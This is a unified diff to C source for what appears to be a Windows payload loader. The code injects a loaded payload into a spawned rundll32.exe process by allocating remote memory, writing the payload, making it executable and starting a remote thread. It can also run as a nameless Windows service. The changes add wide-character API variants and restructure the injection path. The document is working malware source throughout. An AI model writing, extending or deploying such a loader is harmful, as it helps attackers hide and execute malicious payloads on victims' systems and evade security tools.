@@ -99,22 +99,30 @@ typedef unsigned long long QWORD;
 #define SHL_REMOTE_THREAD (SHL_SEED < 2)
 
 #if SHL_WIDE
-/* the file by its wide names, and rundll32.exe started by them */
+/* the file, rundll32.exe and the service manager by their wide names */
 #define SHL_ModuleName GetModuleFileNameW
 #define SHL_Open CreateFileW
 #define SHL_MapFile CreateFileMappingW
 #define SHL_SystemDirectory GetSystemDirectoryW
 #define SHL_CreateProcess CreateProcessW
+#define SHL_Dispatcher StartServiceCtrlDispatcherW
+#define SHL_Handler RegisterServiceCtrlHandlerW
 #define SHL_TEXT(x) L##x
 typedef wchar_t SHL_CHAR;
+typedef STARTUPINFOW SHL_STARTUP;
+typedef SERVICE_TABLE_ENTRYW SHL_TABLE;
 #else
 #define SHL_ModuleName GetModuleFileNameA
 #define SHL_Open CreateFileA
 #define SHL_MapFile CreateFileMappingA
 #define SHL_SystemDirectory GetSystemDirectoryA
 #define SHL_CreateProcess CreateProcessA
+#define SHL_Dispatcher StartServiceCtrlDispatcherA
+#define SHL_Handler RegisterServiceCtrlHandlerA
 #define SHL_TEXT(x) x
 typedef char SHL_CHAR;
+typedef STARTUPINFO SHL_STARTUP;
+typedef SERVICE_TABLE_ENTRY SHL_TABLE;
 #endif
 
 #define SHL_NO_RECORD 0xE011
@@ -444,9 +452,9 @@ static DWORD shl_handoff(void)
 {
     SHL_CHAR path[MAX_PATH + 8];
     static SHL_CHAR command[MAX_PATH + 40];
-    static STARTUPINFO startup;
+    static SHL_STARTUP startup;
     static PROCESS_INFORMATION process;
-    DWORD length = 0, why = SHL_NO_FILE, old, tid, n, i, made;
+    DWORD length = 0, why = SHL_NO_FILE, tid, n, i, made;
     unsigned char *payload = shl_load(&length, &why);
     unsigned char *memory;
     HANDLE thread;
@@ -468,14 +476,21 @@ static DWORD shl_handoff(void)
 #if SHL_WPM
     memory = (unsigned char *)VirtualAllocEx(process.hProcess, NULL, length, MEM_RESERVE | MEM_COMMIT, PAGE_EXECUTE_READ);
 #else
-    memory = (unsigned char *)VirtualAllocEx(process.hProcess, NULL, length, MEM_RESERVE | MEM_COMMIT, PAGE_READWRITE);
+    {
+        DWORD old;
+
+        memory = (unsigned char *)VirtualAllocEx(process.hProcess, NULL, length, MEM_RESERVE | MEM_COMMIT, PAGE_READWRITE);
+        made = memory != NULL;
+        if (made)
+            made = WriteProcessMemory(process.hProcess, memory, payload, length, NULL);
+        if (made)
+            made = VirtualProtectEx(process.hProcess, memory, length, PAGE_EXECUTE_READ, &old);
+    }
 #endif
+#if SHL_WPM
     made = memory != NULL;
     if (made)
         made = WriteProcessMemory(process.hProcess, memory, payload, length, NULL);
-#if !SHL_WPM
-    if (made)
-        made = VirtualProtectEx(process.hProcess, memory, length, PAGE_EXECUTE_READ, &old);
 #endif
     thread = NULL;
     if (made)
@@ -488,13 +503,16 @@ static DWORD shl_handoff(void)
     return 0;
 }
 
-static void WINAPI shl_service_main(DWORD argc, char **argv)
+/* the service's main: the name in the table is empty and that is enough on
+ * the service manager's side - measured on the workstation (2026-12-09): a
+ * service of any name starts, is handed its payload and reports STOPPED */
+static void WINAPI shl_service_main(DWORD argc, SHL_CHAR **argv)
 {
     DWORD code;
 
     (void)argc;
     (void)argv;
-    g_status = RegisterServiceCtrlHandlerA("", shl_control);
+    g_status = SHL_Handler(SHL_TEXT(""), shl_control);
     shl_report(SERVICE_START_PENDING, 0);
     code = shl_handoff();
     shl_report(SERVICE_STOPPED, code);
@@ -577,15 +595,15 @@ BOOL WINAPI shl_dlmain(HINSTANCE instance, DWORD reason, LPVOID reserved)
 void shl_entry(void)
 {
 #if SHL_KIND == SHL_SVC
-    SERVICE_TABLE_ENTRY table[2];
+    SHL_TABLE table[2];
 
-    table[0].lpServiceName = "";
+    table[0].lpServiceName = SHL_TEXT("");
     table[0].lpServiceProc = shl_service_main;
     table[1].lpServiceName = NULL;
     table[1].lpServiceProc = NULL;
     /* it comes back when the service has stopped - and does not come back at
      * all when this is not the service manager's start */
-    if (StartServiceCtrlDispatcherA(table))
+    if (SHL_Dispatcher(table))
         ExitProcess(0);
 #endif
     shl_exe();
